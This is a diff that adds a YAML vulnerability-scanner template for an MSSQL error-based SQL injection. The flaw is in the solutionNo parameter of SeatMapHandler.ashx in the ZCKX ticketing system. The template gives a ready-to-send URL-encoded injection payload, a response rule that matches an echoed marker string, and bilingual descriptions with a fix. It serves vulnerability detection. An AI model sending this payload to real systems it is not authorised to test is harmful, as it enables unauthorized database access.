@@ -1,0 +1,61 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-zckx-seatmaphandler-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /SystemManager/Comm/SeatMapHandler.ashx
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: 'Method=GetZoneInfo&solutionNo=%27+AND+7821+IN+%28SELECT+%28CHAR%28113%29%2BCHAR%28107%29%2BCHAR%28122%29%2BCHAR%28118%29%2BCHAR%28113%29%2B%28SELECT+%28CASE+WHEN+%287821%3D7821%29+THEN+CHAR%2849%29+ELSE+CHAR%2848%29+END%29%29%2BCHAR%28113%29%2BCHAR%28113%29%2BCHAR%28112%29%2BCHAR%28107%29%2BCHAR%28113%29%29%29--+Vjyh'
+    AdditionalParams: ''
+    Remark: solutionNo 参数布尔型报错注入，条件为真时回显 CHAR 拼接的固定串 qkzvq1qqpkq
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: qkzvq1qqpkq
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: 中成科信票务
+Lang: []
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 中成科信票务管理系统 SeatMapHandler.ashx SQL 注入（固定串回显验证）
+    Description: |
+      中成科信票务管理系统 /SystemManager/Comm/SeatMapHandler.ashx 的 solutionNo 参数
+      未做参数化处理，SQL 报错信息直接回显到响应，可通过注入带出固定构造串。
+      判定依据（固定串回显）：payload 构造 CHAR(113)+CHAR(107)+CHAR(122)+CHAR(118)+CHAR(113)
+      +CHAR(49)+CHAR(113)+CHAR(113)+CHAR(112)+CHAR(107)+CHAR(113)，只有响应包含
+      qkzvq1qqpkq 这一随机性串才判定漏洞，正常页面不可能出现，误报率极低。
+      已知边界：需 MSSQL；报错回显被关闭的环境漏报。
+    Solution: |
+      对 solutionNo 参数使用预编译参数化查询；关闭详细错误回显。
+  en:
+    Name: ZCKX Ticketing SeatMapHandler.ashx SQL Injection (Fixed-string Echo Verify)
+    Description: |
+      The solutionNo parameter of /SystemManager/Comm/SeatMapHandler.ashx in the ZCKX ticketing
+      system is not parameterized and SQL errors are echoed, enabling injection of a constructed
+      string.
+      Detection (fixed-string echo): the payload builds CHAR(113)..CHAR(113); a hit requires the
+      random-looking string qkzvq1qqpkq in the response, which normal pages never produce.
+      Known limits: requires MSSQL; environments with error echo disabled are not detected.
+    Solution: |
+      Parameterize solutionNo; disable verbose SQL error output.
